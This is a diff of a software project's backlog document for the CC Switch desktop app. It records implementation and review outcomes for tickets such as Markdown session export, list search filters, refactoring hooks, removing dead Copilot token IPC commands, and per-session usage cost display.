+- Implementer: New sessionMarkdown.ts (builds the transcript and the file name; any content with ``` or ~~~ is wrapped in a longer backtick fence). SessionManagerPage header gets an Export Markdown button and a Copy-as-Markdown icon button, both disabled while messages load or when there are none. save_text_export gets an optional allow-listed `format` (export_filter); usageApi.saveTextExport gets a 3rd arg; added 6 locale keys and a default MSW save_text_export handler. Includes absorbed APP2-16: save_file_dialog, open_file_dialog and open_zip_file_dialog now run through a private run_dialog spawn_blocking helper, with a #[tokio::test].
+- Reviewer: Implementation is correct and complete. export_filter is allow-listed and validated before the dialog opens. save_text_export takes an optional `format`, the literal invoke payload is { defaultName, content, format }, and CSV callers are unchanged. buildSessionMarkdown uses the title -> summary -> sessionId heading order, omits missing metadata, emits ISO times, and wraps content containing ``` or ~~~ in a backtick fence longer than any run inside it. The file name is sanitized, keeps CJK letters, strips leading dots and is capped at 80 characters. The header buttons are disabled while messages load or when there are none. All 6 locale keys exist in all 4 locales with real translations, and the default MSW handler was added. The absorbed APP2-16 work is also correct: run_dialog wraps all three dialogs in spawn_blocking and command signatures are unchanged. Two test gaps, both fixed: (1) the success test only matched the bare i18n key, so it would still pass if the saved path were never interpolated into the toast; (2) the copy-as-Markdown button had no test. Not changed, by design: an unclosed raw-HTML block such as `<!--` in a message could still swallow later headings. The spec only covers code fences.
+
 #### FEA2-16
 
 **Add a search filter to the MCP server list and the installed-skills list**
 
 - Type: feature · Priority: P3 · Effort: M · Review value 3/5, confidence 4/5 (evidence lens: accept, design lens: revise)
-- Batch: C30 (L8_fea) · Status: planned
+- Batch: C30 (L8_fea) · Status: done (review added fixes)
 - Files: `src/lib/listFilter.ts (new; also used by FEA2-08)`, `src/components/common/ListSearchInput.tsx (new)`, `src/components/mcp/UnifiedMcpPanel.tsx`, `src/components/skills/UnifiedSkillsPanel.tsx`, `src/i18n/locales/en.json`, `src/i18n/locales/zh.json`, `src/i18n/locales/zh-TW.json`, `src/i18n/locales/ja.json`, `tests/lib/listFilter.test.ts (new)`, `tests/components/UnifiedSkillsPanel.test.tsx`, `tests/components/UnifiedMcpPanel.test.tsx (new)`
 
 **Problem.** Users who manage many MCP servers or installed skills must scroll the whole list. UnifiedMcpPanel renders every entry of `serverEntries = Object.entries(serversMap)` (src/components/mcp/UnifiedMcpPanel.tsx:52-55, list at :168-180), and UnifiedSkillsPanel renders every installed skill with `skills.map(...)` (src/components/skills/UnifiedSkillsPanel.tsx:437). Neither file contains any search or filter (grep -ci 'search|filter' returns 0 for both). The provider list, session manager, presets, daily memory and skills-discovery pages all have search, so these two lists are the odd ones out. Reusable keys already exist: common.search, common.clear, skills.searchPlaceholder ('Search skill name or repo...') and skills.noResults ('No matching skills found').
@@ -2067,13 +2543,18 @@ Delete the create_backup tests (:920-1018); database/backup.rs has its own backu
 
 **Review notes.** Evidence accept, design revise; no factual conflict (neither panel has any search/filter). Took the design version: reuse existing skills.searchPlaceholder / skills.noResults and add only mcp.searchPlaceholder / mcp.noSearchResults (instead of a generic common.noMatches and a duplicate skills key), a defined listFilter API (parseQueryTerms / matchesTerms / matchesQuery) that FEA2-08 reuses, the filter limited to the installed-skills list, and concrete thresholds/queries. Cross-area overlaps (CFG2-16, FTR2-10, SYN2-04/05/13/14) touch other regions of the same panels.
 
+**Implementation outcome.** done (review added fixes) — batch C30; commits 02de809; review fixes 44afa52.
+
+- Implementer: Added src/lib/listFilter.ts (parseQueryTerms/matchesTerms/matchesQuery/LIST_SEARCH_MIN_ITEMS=5) and the common ListSearchInput (Escape and the X button clear it). Wired into UnifiedMcpPanel (matching also covers the preset tags a row displays) and the installed list of UnifiedSkillsPanel, with no-results states and 2 new mcp.* keys. Deviations: the skills search box sits in its own row above the list, not in the toolbar row, because that row would overflow at the 900px minimum width. Both boxes stay visible while a query is active, so a filter can still be cleared after the list shrinks.
+- Reviewer: listFilter, ListSearchInput and both panel integrations meet the acceptance criteria: AND terms, case-insensitive, CJK, fields joined so a term cannot span two fields, no-results states, the >5 threshold, and header counts stay totals. One defect fixed: ListSearchInput cleared the whole query on any Escape keydown, including an Escape that only cancels an open IME composition (Pinyin or Kana users would lose their query). It now ignores Escape while nativeEvent.isComposing is true, and a test covers this (it fails without the fix). Deviation accepted: the skills search box sits in its own row rather than in the toolbar, because the toolbar would overflow at the 900px minimum width. I checked the `tags ?? presetTags` fallback: it matches the row's `\|\|` fallback for every array value (empty arrays are truthy), so I left it unchanged.
+
 #### FEA2-09
 
 **Extract App.tsx event bridges and window chrome into hooks, fix the onResized listener leak and remove dead views**
 
 - Type: refactor · Priority: P2 · Effort: M · Review value 3/5, confidence 4/5 (evidence lens: revise, design lens: revise)
 - Reissued from phase-1 backlog ticket FEA-15
-- Batch: C35 (final) · Status: planned
+- Batch: C35 (final) · Status: done (review approved)
 - Files: `src/App.tsx`, `src/hooks/useAppEventBridges.ts (new)`, `src/hooks/useWindowChrome.ts (new)`, `src/components/agents/AgentsPanel.tsx (delete)`, `tests/hooks/useWindowChrome.test.tsx (new)`, `tests/hooks/useAppEventBridges.test.tsx (new)`, `tests/integration/App.test.tsx`
 - Depends on: FEA2-07, FEA2-03
 
@@ -2096,13 +2577,18 @@ Delete the create_backup tests (:920-1018); database/backup.rs has its own backu
 
 **Review notes.** Both lenses revise. Took the evidence lens's corrected facts (event names 'webdav-sync-status-updated' / 's3-sync-status-updated', the two non-literal setCurrentView calls only yield 'skills'/'providers', leak is dev/remount-only) and fixed the event names in the test plan, which all three versions still had wrong. Took the design's proposal details (keep capability-test-traceable window calls, no locale edits, explicit sessions-button classes, 'universal' localStorage case) and its FEA2-03 dependency. Added removal of the now-unused UniversalProviderPanel import. Value 3: splits the 1,806-line god-file and deletes dead views (brief asks for refactors); the leak itself is dev-only.
 
+**Implementation outcome.** done (review approved) — batch C35; commits 2154f9e.
+
+- Implementer: The six event listeners moved, in their original order, to src/hooks/useAppEventBridges.ts; provider-switched now uses useTauriEvent and refetches only for the active app. Maximize sync, decorations (now driven by a settingsLoaded boolean) and the window-control handlers moved to src/hooks/useWindowChrome.ts, which now removes a resize listener that resolves after unmount. Also removed: the 'agents'/'universal' views, AgentsPanel.tsx, the UniversalProviderPanel import in App, the sessions fallback effect and hasSessionSupport. App.tsx went from 1811 to 1557 lines.
+- Reviewer: No defects found. What I checked: (1) The six listeners in src/hooks/useAppEventBridges.ts are the original handlers, moved in their original order. provider-switched now uses useTauriEvent. Its handlerRef sees the latest activeApp and refetch, a null payload is guarded, and it no longer re-subscribes when activeApp changes. profile-applied calls invalidateAfterProfileApplied. (2) In src/hooks/useWindowChrome.ts, onResized resolves into a local 'off' variable. If the hook is no longer active, 'off' is called and the function returns; otherwise it is stored for cleanup. There is also an early return between the isMaximized and onResized awaits. I put the old pattern back temporarily: the unmount-before-resolve test failed (1 failed / 4 passed), and after restoring the fix it passes. All window calls use the getCurrentWindow().m() or const w = getCurrentWindow() forms, so the capabilities test still traces them. (3) The decorations effect now depends on a settingsLoaded boolean instead of the settingsData object, as the spec asks. The only effect is that a settings refetch no longer calls setDecorations again; toggling the setting still runs it. (4) Dead views and checks are gone. sharedFeatureApp can only be one of the 7 apps listed, so the sessions fallback and hasSessionSupport were always true. The sessions button classes now match the spec. getInitialView maps a persisted 'agents' or 'universal' view to 'providers'. AgentsPanel.tsx is deleted. The UniversalProviderPanel import is removed from App only; AddProviderDialog still uses it. Nothing else references the removed views, and App.tsx has no listen/onSwitched/onResized/getCurrentWindow left. App.tsx went from 1811 to 1553 lines. (5) The hook tests cover all six events, including the toast branches and unmount. The integration test covers both persisted views and would have failed before this change.
+
 #### FEA2-12
 
 **Keep unsaved Hermes memory edits when switching between the Memory and User tabs**
 
 - Type: fix · Priority: P2 · Effort: S · Review value 3/5, confidence 4/5 (evidence lens: accept, design lens: accept)
 - Reissued from phase-1 backlog ticket FEA-05
-- Batch: C30 (L8_fea) · Status: planned
+- Batch: C30 (L8_fea) · Status: done (review approved)
 - Files: `src/components/hermes/HermesMemoryPanel.tsx`, `tests/components/HermesMemoryPanel.test.tsx (new)`
 
 **Problem.** src/components/hermes/HermesMemoryPanel.tsx:36-47: each MemoryTabPane keeps its draft in local state (`const [content, setContent] = useState(''); const [loaded, setLoaded] = useState(false);`), and the comment says later refetches 'must not clobber in-flight user edits'. However, the panes are rendered inside Radix `<TabsContent value='memory'>` and `<TabsContent value='user'>` (:164-173) without forceMount, and Radix unmounts inactive TabsContent. Switching from Memory to User and back therefore unmounts the pane, silently discards unsaved edits, and rehydrates from the server copy. There is no dirty indicator or warning. src/components/ui/tabs.tsx:37-49 forwards all props to TabsPrimitive.Content, so forceMount is available.
@@ -2120,6 +2606,11 @@ Delete the create_backup tests (:920-1018); database/backup.rs has its own backu
 
 **Review notes.** Both lenses accept (verified drafts live in MemoryTabPane local state and both panes sit in TabsContent without forceMount at :164-173; tabs.tsx forwards props). Took the design's lift-state fallback and save assertion and the evidence lens's mock list and risk notes; added that queries must be scoped to the active panel because with forceMount Radix does not set `hidden` and jsdom ignores the Tailwind class.
 
+**Implementation outcome.** done (review approved) — batch C30; commits c54b385.
+
+- Implementer: Both HermesMemoryPanel TabsContent elements now use forceMount plus `data-[state=inactive]:hidden`, so drafts survive tab switches. New tests/components/HermesMemoryPanel.test.tsx; I confirmed it fails without the fix.
+- Reviewer: No defects. Both TabsContent elements now use forceMount plus data-[state=inactive]:hidden, and tailwind-merge resolves the mt-2/mt-4 clash. Hydrate-once drafts survive tab switches, and Save saves the active pane. I confirmed the new test fails against the pre-fix component and passes with the fix.
+
 ### QA — Tooling, CI, i18n hygiene & build
 
 #### QA2-01
@@ -2127,7 +2618,7 @@ Delete the create_backup tests (:920-1018); database/backup.rs has its own backu
 **Remove the 11 legacy copilot_* auth/token IPC commands superseded by auth_*, including copilot_get_token which hands the raw GitHub Copilot token to the webview**
 
 - Type: security · Priority: P3 · Effort: S · Review value 3/5, confidence 5/5 (evidence lens: revise, design lens: accept)
-- Batch: C36 (final) · Status: planned
+- Batch: C36 (final) · Status: done (review approved)
 - Files: `src-tauri/src/commands/copilot.rs`, `src-tauri/src/lib.rs`, `src-tauri/src/proxy/providers/copilot_auth.rs (only CopilotAuthManager items rustc reports dead after the removal; expected: list_accounts and is_authenticated)`, `src/lib/api/copilot.ts`, `src/lib/api/index.ts`, `tests/ipc/commandContract.test.ts (count floors only; required)`
 
 **Problem.** GitHub Copilot login moved to the generic managed-auth commands (src/lib/api/auth.ts:36-93 invoke auth_start_login / auth_poll_for_account / auth_list_accounts / auth_get_status / auth_remove_account / auth_set_default_account / auth_logout; used by src/components/providers/forms/hooks/useManagedAuth.ts:36-131). The old per-provider commands are still registered at src-tauri/src/lib.rs:1555-1565 and implemented in src-tauri/src/commands/copilot.rs:22-178 (copilot_start_device_flow :22, copilot_poll_for_auth :38, copilot_poll_for_account :67, copilot_list_accounts :92, copilot_remove_account :101, copilot_set_default_account :114, copilot_get_auth_status :129, copilot_is_authenticated :138, copilot_logout :145, copilot_get_token :156, copilot_get_token_for_account :166). Their only callers are TS wrappers that nothing imports: src/lib/api/copilot.ts:60 copilotStartDeviceFlow, :72 copilotPollForAuth, :83 copilotGetAuthStatus, :90 copilotLogout, :99 copilotIsAuthenticated, :120 copilotGetToken, :177 copilotListAccounts, :190 copilotPollForAccount, :203 copilotRemoveAccount, :212 copilotSetDefaultAccount, :226 copilotGetTokenForAccount (no reference in src or tests; the namespace re-export `export * as copilotApi` at src/lib/api/index.ts:18 is never used either). The IPC contract test only checks that invoked names are registered, so these dead commands are invisible to it. Two of them return a live secret to the renderer: `pub async fn copilot_get_token(...) -> Result<String, String> { ... auth_manager.get_valid_token() }` (copilot.rs:156-162) and copilot_get_token_for_account (:166-177). Script running in the webview (for example after an XSS in rendered provider or usage content) could read the short-lived Copilot API token through an endpoint the app itself never uses. Defense in depth only: the webview is the app's own bundled renderer, and provider API keys reach it by design. The main value is removing dead IPC surface. Removing them shrinks the IPC surface and deletes about 300 lines of unmaintained code.
@@ -2151,12 +2642,17 @@ Delete the create_backup tests (:920-1018); database/backup.rs has its own backu
 
 **Review notes.** Both lenses verified the 11 dead commands/wrappers and the token-returning endpoints. Merged: design's explicit deletion list, kept items and import cleanup; evidence's toned-down security framing (needs a compromised renderer; short-lived Copilot API token), P3, and the expected dead CopilotAuthManager methods. Lenses disagreed on the contract floor (evidence 200, design 250): chose 200 because QA2-02 (-10), SVP2-10, SVP2-12, FTR2-01 and SYN2-08 together push registered below 250; also lowered the calls floor to 150 for the same reason.
 
+**Implementation outcome.** done (review approved) — batch C36; commits 29109d0.
+
+- Implementer: Deleted the 11 legacy copilot_* commands, including copilot_get_token(_for_account), together with their generate_handler! entries, the TS wrappers, CopilotDeviceCodeResponse, CopilotAuthStatus and the copilotApi namespace export. GitHubAccount and the models/usage commands are kept, and the contract floors are now 200/150 with an explanatory comment. One deviation: rustc did not report CopilotAuthManager::list_accounts or is_authenticated as dead, because CopilotAuthManager is reachable through the pub CopilotAuthState, but grep found no callers, so I deleted both as the ticket expected.
+- Reviewer: None. All 11 copilot_* commands, their generate_handler! entries, the 11 TS wrappers, CopilotDeviceCodeResponse, CopilotAuthStatus and the copilotApi namespace export are gone. The acceptance grep finds nothing in src, src-tauri/src or tests. The models/usage commands are still registered and still invoked by ClaudeFormFields, UsageScriptModal and lib/query/copilot.ts, and GitHubAccount is still exported. No remaining command hands a Copilot token to the webview: codex_oauth only uses tokens server-side. The floors are now 200/150 with an explanatory comment, and they changed only in the QA2-01 commit. One deviation: list_accounts and is_authenticated were deleted after grep, because rustc can't flag them while CopilotAuthManager is reachable through the pub CopilotAuthState. That is justified, since grep shows no remaining callers. CopilotAuthManager::get_account was already dead before this batch and is out of scope.
+
 #### QA2-R1
 
 **Build cc_switch_lib as an rlib only on desktop (drop the mobile-only staticlib/cdylib crate types)**
 
 - Type: perf · Priority: P2 · Effort: S · Review value 3/5, confidence 4/5 (evidence lens: accept, design lens: missing)
-- Batch: C33 (L2_pxt_qa) · Status: planned
+- Batch: C33 (L2_pxt_qa) · Status: done, ported to the integration branch (review approved)
 - Files: `src-tauri/Cargo.toml`
 
 **Problem.** src-tauri/Cargo.toml:15 `crate-type = ["staticlib", "cdylib", "rlib"]` is the Tauri mobile template default (staticlib for iOS, cdylib for Android). CC Switch has no mobile target: no `tauri android`/`tauri ios` in package.json or .github/workflows, src-tauri/gen/ holds only schemas (no android/apple projects), and the only mobile hook is the inert `#[cfg_attr(mobile, tauri::mobile_entry_point)]` (lib.rs:291). Cargo builds every crate type of the library whenever the bin or an integration test needs it, in one rustc invocation. The existing debug target shows the cost: /home/user/seed-target/debug/deps/libcc_switch_lib.a (460,232,662 B), libcc_switch_lib.so (7,441,088 B) and libcc_switch_lib.rlib (140,168,912 B) were all written at 22:16:18-19 by the same lib build, right before the cc_switch bin and the test binaries were linked. So every Rust edit followed by `cargo build`/`cargo test` writes a ~460 MB static archive and links a cdylib nobody uses. In release (`tauri build`, profile.release lto="thin", codegen-units=1) the unused cdylib gets its own LTO link as well, on all three CI/release OSes.
@@ -2174,13 +2670,18 @@ Delete the create_backup tests (:920-1018); database/backup.rs has its own backu
 
 **Review notes.** New ticket from the evidence lens (design lens did not review it; did that lens here). Verified Cargo.toml:15 crate-type = [staticlib, cdylib, rlib], no mobile tooling anywhere, main.rs only calls cc_switch_lib::run(), and build.rs link args do not depend on the cdylib. A one-line config change with a real dev-loop and CI/release win (no 460 MB .a or unused cdylib link per lib rebuild), fully verifiable with cargo test --no-run in the container. Fits the area's perf mix; no other area proposes it.
 
+**Implementation outcome.** done, ported to the integration branch (review approved) — batch C33p; commits da14a89.
+
+- Implementer: Ported 8d0a729 cleanly: [lib] crate-type = ["rlib"] with a comment saying to restore staticlib/cdylib for a mobile port. cargo metadata reports ['rlib'] and Cargo.lock is unchanged. After test --no-run, deps holds only libcc_switch_lib-<hash>.rlib and no .a/.so. The file name now carries a hash because cargo only drops the hash when there are multiple crate types.
+- Reviewer: None. The [lib] crate-type is now ["rlib"], with a comment saying to restore staticlib/cdylib for mobile. name and doctest=false are kept. Cargo.lock is unchanged. Nothing in .github, package.json or the scripts references libcc_switch_lib or mobile targets, and src-tauri/gen does not exist. build.rs's Windows /MANIFEST args do not depend on the cdylib. After I deleted the seeded .a/.so/.rlib and ran test --no-run, deps held only libcc_switch_lib-e0c9e350fb5d9b1f.rlib, with no .a/.so/.dylib/.dll/.lib. The file name carries a hash because there is now a single crate type. That meets the intent of the AC (an rlib is present, no staticlib/cdylib).
+
 #### QA2-02
 
 **Delete 10 registered-but-dead Tauri commands (incl. get_upstream_proxy_status) and assert every registered command is reachable from a used invoke() wrapper**
 
 - Type: refactor · Priority: P2 · Effort: M · Review value 3/5, confidence 4/5 (evidence lens: revise, design lens: revise)
 - Reissued from phase-1 backlog ticket QA-20
-- Batch: C36 (final) · Status: planned
+- Batch: C36 (final) · Status: done (review approved)
 - Files: `src-tauri/src/lib.rs`, `src-tauri/src/commands/config.rs`, `src-tauri/src/commands/plugin.rs`, `src-tauri/src/commands/deeplink.rs`, `src-tauri/src/commands/hermes.rs`, `src-tauri/src/commands/global_proxy.rs`, `src-tauri/src/claude_plugin.rs (delete claude_config_status / is_claude_config_applied; rewrite 3 test assertions)`, `src-tauri/src/config.rs (delete ConfigStatus + get_claude_config_status, config.rs:1044-1058)`, `src/lib/api/config.ts`, `src/lib/api/globalProxy.ts`, `tests/ipc/commandContract.test.ts`
 - Depends on: QA2-01
 
@@ -2204,12 +2705,17 @@ Delete the create_backup tests (:920-1018); database/backup.rs has its own backu
 
 **Review notes.** Both lenses revise; facts agree on the 7 never-referenced commands and the dead-wrapper group. Lenses disagreed on stream_check_all_providers: evidence keeps it (FTR2-11 wires it), design deletes it. Checked rev_FTR.json: FTR2-11 is accepted and wires streamCheckAllProviders into 'Check all', so it is kept and allowlisted (10 deletions). Both keep restore_env_backup (CFG-14 hardening, CFG2-R2 undo). Took the design's wrapper-aware guard (a naive registered->invoked check misses all 11 QA2-01 commands; spot-checked 17 of the dead wrappers by grep: 0 references outside src/lib/api), evidence's exact helper deletions (config.rs:1044-1058, claude_plugin.rs:135/140 verified) and the 'clippy lints the non-test lib target' rule, and evidence's honest framing of the proxy-URL exposure. Floors owned by QA2-01.
 
+**Implementation outcome.** done (review approved) — batch C36; commits e3ecc50.
+
+- Implementer: Deleted the 10 listed commands plus the 6 legacy skill commands from absorbed SYN2-08, along with their dead helpers. That covers ConfigStatus, the claude_plugin status/applied helpers and is_managed_config (which rustc flagged once is_claude_config_applied was gone), UpstreamProxyStatus, Skill/list_skills/copy_to_app and the TS wrappers and types; the three plugin tests were rewritten to use a test-local applied() helper. The new AST-based registered -> live invoke() guard has a stale-allowlist check and 4 inline-fixture resolver tests, and ALLOW_UNINVOKED holds the 20 entries found on this tree. Versus the ticket's expected 22: restore_env_backup, reset_circuit_breaker, check_provider_limits and update_endpoint_last_used already have live callers or are already gone here; is_live_takeover_active and switch_proxy_provider were added (their only wrappers became unused after QA-11/FEA2-03). copy_file/delete_file were moved above config.rs's test module, because deleting ConfigStatus made clippy items_after_test_module fire.
+- Reviewer: None. The 10 listed commands and the 6 legacy skill commands (absorbed SYN2-08) are deleted along with their dead Rust and TS helpers and types, and none of the deleted names appears in src, src-tauri/src or tests. stream_check_all_providers and restore_env_backup are still registered. Moving copy_file/delete_file above the test module is needed: the derive on the deleted ConfigStatus had been suppressing clippy's items_after_test_module lint. The three claude_plugin tests are kept, and the test-local applied() helper behaves the same as the deleted is_managed_config. No new allow(dead_code). I re-ran the liveness rule myself with an independent script. It finds exactly the 20 ALLOW_UNINVOKED entries (15 reached only through unused wrappers plus 5 never invoked). The ticket expected 22; the gap is explained by restore_env_backup and reset_circuit_breaker now having live callers and check_provider_limits and update_endpoint_last_used already being gone. Every resolved wrapper name in src/lib/api is a real function or method name, so there are no mis-resolved locals. I checked the guard fails when it should, then reverted the edits: with the getRequestLogs references renamed it fails naming get_request_logs and src/lib/api/usage.ts:136, and with a bogus allowlist entry added it fails as a stale entry. The inline-fixture resolver tests cover all four cases in the test plan.
+
 #### QA2-08
 
 **Make the Rust integration tests independent of root privileges and of a previous test's panic**
 
 - Type: fix · Priority: P2 · Effort: S · Review value 3/5, confidence 5/5 (evidence lens: accept, design lens: accept)
-- Batch: C33 (L2_pxt_qa) · Status: planned
+- Batch: C33 (L2_pxt_qa) · Status: done, ported to the integration branch (review approved)
 - Files: `src-tauri/tests/import_export_sync.rs`, `src-tauri/tests/support.rs`
 
 **Problem.** (1) tests/import_export_sync.rs:1205-1241 export_sql_returns_error_for_invalid_path uses `PathBuf::from("/nonexistent/directory")` on Unix and expects an error. Database::export_sql (src-tauri/src/database/backup.rs:131-139) first calls `fs::create_dir_all(parent)`, so as root (CI containers, this sandbox) the call succeeds: the test creates /nonexistent/directory/export.sql on the host and then fails at `.expect_err("export to invalid path should fail")`. Phase-1 known follow-up: 'fails when tests run as root'. (2) tests/support.rs:86-90 `test_mutex()` returns a plain std Mutex, and 150 call sites in 11 test files do `test_mutex().lock().expect("acquire test mutex")` (2 more use .expect("test mutex poisoned")). One panicking test poisons the mutex, and every later test in that binary then fails with PoisonError, which buries the real failure under dozens of follow-on failures. The lib's own test guards already recover (e.g. src-tauri/src/services/provider/mod.rs:216-221 `.lock().unwrap_or_else(|err| err.into_inner())`), and the integration support module does not.
@@ -2230,6 +2736,11 @@ Delete the create_backup tests (:920-1018); database/backup.rs has its own backu
 
 **Review notes.** Both lenses accept; verified import_export_sync.rs:1205-1241 exports to /nonexistent/directory while export_sql calls create_dir_all first (fails as root, phase-1 known follow-up), and support.rs:86-90 returns a plain Mutex used by ~152 .lock().expect() sites. Took the design version: the poisoning self-test goes into import_export_sync.rs, not a new test binary (keeps QA2-09 simple).
 
+**Implementation outcome.** done, ported to the integration branch (review approved) — batch C33p; commits 691c6ee.
+
+- Implementer: Ported 3c247a6 cleanly. export_sql_returns_error_for_invalid_path now exports below a regular 'blocker' file in a tempdir and checks the blocker's content is unchanged. test_mutex() returns a TestMutex that recovers from poisoning, with the poisoning self-test in import_export_sync.rs. I re-checked the current tree: all 155 test_mutex() call sites still use .lock().expect(..) or .is_ok(), no new test file, and current export_sql still calls create_dir_all and then atomic_write_private.
+- Reviewer: None. export_sql_returns_error_for_invalid_path now exports to tempdir/blocker/sub/export.sql, with blocker a regular file. It keeps the IoContext/Io match, checks that Io paths start with the blocker path, drops the cfg!(windows) branch and the unused PathBuf import, and asserts the blocker content is unchanged. strace as root shows mkdir(.../blocker/sub) = ENOTDIR and no access to /nonexistent. On Windows, create_dir_all reaches mkdir(blocker), which fails with AlreadyExists, and is_dir() is false, so the test still gets an error. support.rs: TestMutex(Mutex<()>) with lock() -> Result<MutexGuard, Infallible> using unwrap_or_else(PoisonError::into_inner), plus the doc comment about reset_test_fs() the spec asked for. I checked that every lock site is followed by reset_test_fs(). All 155 test_mutex() call sites compile unchanged. The poison self-test is in import_export_sync.rs, and no new test file was added. It is not tautological: with the old plain Mutex, lock().is_ok() would return false after the poisoning.
+
 ### FTR — Product features (cross-stack)
 
 #### FTR2-03
@@ -2237,7 +2748,7 @@ Delete the create_backup tests (:920-1018); database/backup.rs has its own backu
 **Show a session's token usage and estimated cost in the Session Manager (Claude Code, Codex, Gemini CLI)**
 
 - Type: feature · Priority: P1 · Effort: M · Review value 4/5, confidence 4/5 (evidence lens: accept, design lens: revise)
-- Batch: C14 (L4_usage) · Status: planned
+- Batch: C14 (L4_usage) · Status: done (review added fixes)
 - Files: `src-tauri/src/services/usage_stats.rs`, `src-tauri/src/commands/usage.rs`, `src-tauri/src/lib.rs`, `src/types/usage.ts`, `src/lib/api/usage.ts`, `src/lib/query/usage.ts`, `src/components/sessions/SessionUsageSummary.tsx (new)`, `src/components/sessions/SessionManagerPage.tsx`, `src/i18n/locales/en.json`, `src/i18n/locales/zh.json`, `src/i18n/locales/zh-TW.json`, `src/i18n/locales/ja.json`, `tests/msw/handlers.ts`, `tests/components/SessionUsageSummary.test.tsx (new)`, `tests/components/SessionManagerPage.test.tsx`
 
 **Problem.** Per-request usage already carries the client's session id: proxy_request_logs.session_id with idx_request_logs_session (src-tauri/src/database/schema.rs:208/:224). Claude transcript imports store the transcript `sessionId` (services/session_usage.rs:283-285 -> row at :629-660), Codex imports store the session_meta thread id (session_usage_codex.rs:72-78, :569-575), Gemini imports store the top-level `sessionId` (session_usage_gemini.rs:152-154, :204), and proxied Claude requests store the x-claude-code-session-id / metadata session (proxy/session.rs:269-345) while Codex proxy rows use `codex_{id}` (session.rs:295/:312). The Session Manager identifies the same sessions with the same ids (session_manager/providers/claude.rs:141-145 `sessionId`, codex.rs:321-325 session_meta payload.id, gemini.rs:144 `sessionId`). Yet the session detail header (src/components/sessions/SessionManagerPage.tsx:1413-1480) shows only time, project dir and source path, and no command aggregates usage by session, so users cannot answer 'what did this conversation cost?'.
@@ -2259,12 +2770,17 @@ Delete the create_backup tests (:920-1018); database/backup.rs has its own backu
 
 **Review notes.** Evidence lens accepted (all id mappings verified end to end: proxy session ids, 'codex_' prefix, Claude/Codex transcript ids matching the Session Manager); design lens revised and extended to Gemini CLI, which I re-verified at HEAD (session_usage_gemini.rs:152-156 stores the top-level sessionId; session_manager/providers/gemini.rs:144 reads the same key). Took the design proposal (explicit app mapping + rejection, Decimal sum after maybe_backfill_log_costs, has_unpriced mirroring isUnpricedUsage incl. multiplier 0, query key under usageKeys.all, default MSW handler) plus the evidence lens's app-isolation test. High value with existing data, no schema change.
 
+**Implementation outcome.** done (review added fixes) — batch C14; commits 45e8508; review fixes 63b9484.
+
+- Implementer: Adds Database::get_session_usage (claude/codex/gemini only; other apps, empty ids and ids over 200 chars return InvalidInput; codex also matches the codex_ prefix; uses the dedup filter; backfills costs in one transaction, then sums with Decimal; hasUnpriced follows the same rules as isUnpricedUsage), the get_session_usage command, useSessionUsage (enabled only for SESSION_USAGE_APPS, staleTime 30s), and a SessionUsageSummary item at the end of the Session Manager detail meta row with the models and retention note in a tooltip. inputTokens is cache-normalized fresh input, and the summary's 'cache' figure is cache read plus cache write.
+- Reviewer: (1) Correctness bug: the session query used the global effective_usage_log_filter, so a transcript row was dropped whenever ANY proxy row duplicated it, even one with a generated random session id. Gemini proxy requests always get a generated id: extract_session_id only reads headers and metadata for claude and codex, and falls back to a new UUID otherwise. Codex and Claude requests without a session header get one too. So a proxied Gemini CLI session showed no usage or only part of it, which breaks AC1. Fixed by factoring the dedup SQL into usage_log_dedup_filter(alias, proxy_condition). effective_usage_log_filter produces the same SQL as before apart from one blank line. get_session_usage now passes 'AND proxy_dedup.session_id IN (?2, ?3)', so only a proxy row from the same session (including the codex_ prefixed id) removes a transcript row. A duplicate is still counted once. (2) hasUnpriced was true for models priced at zero (for example :free), because their backfilled cost is still 0. The session would then say 'includes unpriced requests' while the unpriced-models list showed nothing to fix. hasUnpriced now also requires that resolve_log_pricing finds no price; the lookup comes from the pricing cache and adds no query. Added two Rust tests (Gemini transcript rows duplicated only by another session's proxy row; free-priced model is not unpriced). Both fail on the old code and pass now. Everything else checked out: the codex_ prefix, app isolation, InvalidInput for other apps and bad ids, Decimal summing after the transactional backfill, the models list capped at 5, the enabled gate for SESSION_USAGE_APPS, the OpenCode no-request test, i18n in all 4 locales, and placement only in the meta row.
+
 #### FTR2-12
 
 **List models seen in usage logs that have no pricing and add their price in one click**
 
 - Type: feature · Priority: P1 · Effort: M · Review value 4/5, confidence 4/5 (evidence lens: revise, design lens: revise)
-- Batch: C14 (L4_usage) · Status: planned
+- Batch: C14 (L4_usage) · Status: done (review added fixes)
 - Files: `src-tauri/src/services/usage_stats.rs`, `src-tauri/src/commands/usage.rs`, `src-tauri/src/lib.rs`, `src/types/usage.ts`, `src/lib/api/usage.ts`, `src/lib/query/usage.ts`, `src/components/usage/PricingConfigPanel.tsx`, `src/components/usage/UnpricedModelsSection.tsx (new)`, `src/i18n/locales/en.json`, `src/i18n/locales/zh.json`, `src/i18n/locales/zh-TW.json`, `src/i18n/locales/ja.json`, `tests/msw/handlers.ts`, `tests/components/UnpricedModelsSection.test.tsx (new)`
 
 **Problem.** When a request's model has no matching row in model_pricing its cost stays 0 and the log row shows 'Unpriced' (src/components/usage/RequestLogTable.tsx:293 and :385-389), so dashboard totals silently under-report. Many recent changelog entries are just seeding prices for new models (GPT-5.6 tiers, Hunyuan Hy3, ...), and users with custom gateways or new models have no way to discover which models are missing: the pricing panel only lists configured prices and an empty 'Add' form (handleAddNew, src/components/usage/PricingConfigPanel.tsx:190-200). The matching logic needed to decide 'unpriced' already exists (find_model_pricing_row with exact + prefix candidates, src-tauri/src/services/usage_stats.rs:2050-2075, and the pricing_model-first rule in get_log_model_pricing_cached, :1999-2037), and saving a price already backfills old zero-cost rows (update_model_pricing -> backfill_missing_usage_costs_for_model, src-tauri/src/commands/usage.rs:274-276).
@@ -2286,12 +2802,17 @@ Delete the create_backup tests (:920-1018); database/backup.rs has its own backu
 
 **Review notes.** Both lenses revise with the same correction: the candidate's SQL key COALESCE(NULLIF(pricing_model,''), model) diverges from get_log_model_pricing_cached for placeholder pricing_model/model values. Re-read usage_stats.rs:1999-2037 at HEAD: basis = pricing_model if not a placeholder, else model if not a placeholder, else request_model if it differs from model - the design proposal mirrors this exactly in Rust. Took the design version (cost <= 0 like the backfill plus multiplier != 0 like isUnpricedUsage, merged groups with app list, prefill with model_pricing_candidates(basis)[0] so the saved price matches). High value: silently under-reported totals.
 
+**Implementation outcome.** done (review added fixes) — batch C14; commits d04c6c2; review fixes 78c1a20.
+
